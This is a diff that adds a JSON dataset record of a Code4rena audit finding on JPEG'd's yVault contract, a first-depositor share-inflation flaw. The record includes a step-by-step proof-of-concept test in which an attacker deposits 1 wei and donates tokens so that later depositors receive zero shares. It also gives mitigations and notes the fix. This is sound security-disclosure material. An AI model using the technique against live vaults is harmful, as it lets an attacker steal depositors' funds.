@@ -1,0 +1,119 @@
+{
+  "assignment": {
+    "category": "vault_yield",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "vault_yield.first_depositor"
+    ],
+    "subcategory": "first_depositor"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "_Submitted by hickuphh3, also found by 0xDjango, berndartmueller, cmichel, hyh, and WatchPug_\n\n[yVault.sol#L148-L153](https://github.com/code-423n4/2022-04-jpegd/blob/main/contracts/vaults/yVault/yVault.sol#L148-L153)<br>\n\nThe attack vector and impact is the same as [TOB-YEARN-003](https://github.com/yearn/yearn-security/blob/master/audits/20210719\\_ToB_yearn_vaultsv2/ToB\\_-\\_Yearn_Vault_v\\_2\\_Smart_Contracts_Audit_Report.pdf), where users may not receive shares in exchange for their deposits if the total asset amount has been manipulated through a large \u201cdonation\u201d.\n\n### Proof of Concept\n\n*   Attacker deposits 1 wei to mint 1 share\n*   Attacker transfers exorbitant amount to the `StrategyPUSDConvex` contract to greatly inflate the share\u2019s price. Note that the strategy deposits its entire balance into Convex when its `deposit()` function is called.\n*   Subsequent depositors instead have to deposit an equivalent sum to avoid minting 0 shares. Otherwise, their deposits accrue to the attacker who holds the only share.\n\nInsert this test into [`yVault.ts`](https://github.com/code-423n4/2022-04-jpegd/blob/main/tests/yVault.ts).\n\n```jsx\nit.only(\"will cause 0 share issuance\", async () => {\n  // mint 10k + 1 wei tokens to user1\n  // mint 10k tokens to owner\n  let depositAmount = units(10_000);\n  await token.mint(user1.address, depositAmount.add(1));\n  await token.mint(owner.address, depositAmount);\n  // token approval to yVault\n  await token.connect(user1).approve(yVault.address, 1);\n  await token.connect(owner).approve(yVault.address, depositAmount);\n  \n  // 1. user1 mints 1 wei = 1 share\n  await yVault.connect(user1).deposit(1);\n  \n  // 2. do huge transfer of 10k to strategy\n  // to greatly inflate share price (1 share = 10k + 1 wei)\n  await token.connect(user1).transfer(strategy.address, depositAmount);\n  \n  // 3. owner deposits 10k\n  await yVault.connect(owner).deposit(depositAmount);\n  // receives 0 shares in return\n  expect(await yVault.balanceOf(owner.address)).to.equal(0);\n\n  // user1 withdraws both his and owner's deposits\n  // total amt: 20k + 1 wei\n  await expect(() => yVault.connect(user1).withdrawAll())\n    .to.changeTokenBalance(token, user1, depositAmount.mul(2).add(1));\n});\n```\n\n### Recommended Mitigation Steps\n\n*   [Uniswap V2 solved this problem by sending the first 1000 LP tokens to the zero address](https://github.com/Uniswap/v2-core/blob/master/contracts/UniswapV2Pair.sol#L119-L124). The same can be done in this case i.e. when `totalSupply() == 0`, send the first min liquidity LP tokens to the zero address to enable share dilution.\n*   Ensure the number of shares to be minted is non-zero: `require(_shares != 0, \"zero shares minted\");`\n\n**[spaghettieth (JPEG'd) confirmed, but disagreed with High severity](https://github.com/code-423n4/2022-04-jpegd-findings/issues/12)**\n\n**[spaghettieth (JPEG'd) resolved and commented](https://github.com/code-423n4/2022-04-jpegd-findings/issues/12#issuecomment-1099249025):**\n > Fixed in [jpegd/core#16](https://github.com/jpegd/core/pull/16).\n\n\n\n***\n\n",
+    "contest_id": "107",
+    "contest_link": "https://code4rena.com/contests/2022-04-jpegd-contest",
+    "contest_prize_txt": "$100,000 USDC",
+    "finders_count": 6,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2022-04-jpegd-findings/issues/12",
+    "id": "1907",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "cmichel"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hickuphh3"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xDjango"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "WatchPug"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "berndartmueller"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hyh"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "First Depositor Issue"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "250",
+    "protocol_name": "JPEG'd",
+    "protocols_protocol": {
+      "name": "JPEG'd",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Lending"
+          },
+          "score": 1
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Leveraged Farming"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 4,
+    "read": false,
+    "report_date": {},
+    "slug": "h-01-yvault-first-depositor-can-break-minting-of-shares-code4rena-jpegd-jpegd-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-04-jpegd",
+    "sponsor_link": "https://twitter.com/jpegd_69",
+    "sponsor_name": "JPEG'd",
+    "summary": "\nThis bug report is about a vulnerability in the yVault contract, which is part of the 2022-04-jpegd repository on Github. The vulnerability is similar to TOB-YEARN-003, where users may not receive shares in exchange for their deposits if the total asset amount has been manipulated through a large \u201cdonation\u201d. To demonstrate the vulnerability, the report provides a proof of concept which involves an attacker depositing 1 wei to mint 1 share, transferring an exorbitant amount to the StrategyPUSDConvex contract to inflate the share\u2019s price, and then having subsequent depositors deposit an equivalent sum to avoid minting 0 shares. This will allow the attacker to accrue all of the deposits. \n\nThe report then provides two recommended mitigation steps to solve this problem. The first is to send the first 1000 LP tokens to the zero address, as was done in the Uniswap V2 contract. The second is to ensure that the number of shares to be minted is non-zero. Both of these steps should be implemented to prevent this vulnerability from occurring.",
+    "title": "[H-01] yVault: First depositor can break minting of shares"
+  }
+}
